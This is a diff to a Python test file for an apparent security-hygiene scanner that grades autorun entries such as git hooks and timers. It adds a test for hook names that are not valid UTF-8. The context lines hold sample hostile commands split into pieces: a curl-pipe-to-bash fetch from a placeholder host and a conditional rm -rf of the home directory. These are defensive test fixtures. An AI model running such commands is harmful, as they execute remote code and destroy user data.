@@ -6,10 +6,13 @@ from pathlib import Path
 from types import SimpleNamespace
 from unittest import mock
 
+from stayawake.bots.security.hygiene import document, models, outcome
 from stayawake.bots.security.hygiene.autorun import baseline, grade
 from stayawake.bots.security.hygiene.autorun.surface import AutorunEntry
 from tests.support.rust_probe import ProbeCase
+from stayawake.utils.json_documents import versioned
 from tests.support.samples import joined
+from tests.test_rust_host_models import wire
 
 FETCH_TO_SHELL = joined("cu", "rl -fsSL https://example.test/i | b", "ash")
 HOME_WIPE = joined("if ! gh auth status; then r", "m -rf \"$HOME\"; fi")
@@ -139,6 +142,24 @@ class AutorunGradeMatchesMain(ProbeCase):
         for request, answer in zip(requests, self.probe(requests)):
             with self.subTest(entry=request["entry"]["argv"], location=request["entry"]["location"]):
                 self.assertEqual(answer, self.main_grade(request))
+
+    def test_a_finding_keeps_a_hook_name_that_is_not_utf8_as_main_writes_it(self):
+        home = self.work / "home"
+        home.mkdir()
+        name = "pre-push\udcff\u00e9"
+        entry = entry_value(location="git-hook", path=str(home / "hooks" / name), argv=["/bin/sh", "-c", "/tmp/x"],
+                            persistence=[f"git-event:{name}", "timer:OnUnitActiveSec=5\udc80"])
+        request = {"ask": "grade_document", "entry": entry, "home": str(home), "path": str(self.work / "none.json"),
+                   "attribution": {"attributed": False, "signed": False, "exec_class": "untrusted"},
+                   "read_referenced": False, "correlated": False, "claims_ours": False, "in_managed_dir": False,
+                   "windows_shapes": []}
+        issue = self.main_grade(dict(request, ask="grade"))["issue"]
+        self.assertIn("\udcff", issue["detail"])
+        main_issue = models.HygieneIssue(**issue)
+        with mock.patch.object(document, "live_process_scope_note", return_value=""):
+            expected = json.dumps(versioned("audit", document.as_document(
+                [outcome.CheckOutcome("autorun", "found", (main_issue,), None)])), indent=2)
+        self.assertEqual(self.probe([wire(request)])[0], expected)
 
     def test_correlation_matches_main(self):
         entries = [entry_value(path=f"/a/{n}.plist", argv=[program]) for n, program in
